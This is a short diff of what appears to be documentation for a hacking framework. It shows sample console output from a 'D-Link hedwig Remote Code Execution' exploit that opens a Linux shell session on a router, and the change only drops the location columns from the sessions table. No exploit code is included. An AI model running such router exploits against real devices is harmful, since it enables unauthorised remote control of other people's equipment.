@@ -53,9 +53,9 @@ Exploit completed and we got our session.
  
 Opened Sessions:
  
-    ID    Platform    Type     Host           Port    Latitude      Longitude    
-    --    --------    ----     ----           ----    --------      ---------    
-    0     linux       shell    192.168.1.1    8888    [redacted]    [redacted]
+    ID    Platform    Type     Host           Port
+    --    --------    ----     ----           ----
+    0     linux       shell    192.168.1.1    8888
  
 (hsf: exploit: D-Link hedwig Remote Code Execution)> sessions -i 0
 [*] Interacting with session 0...
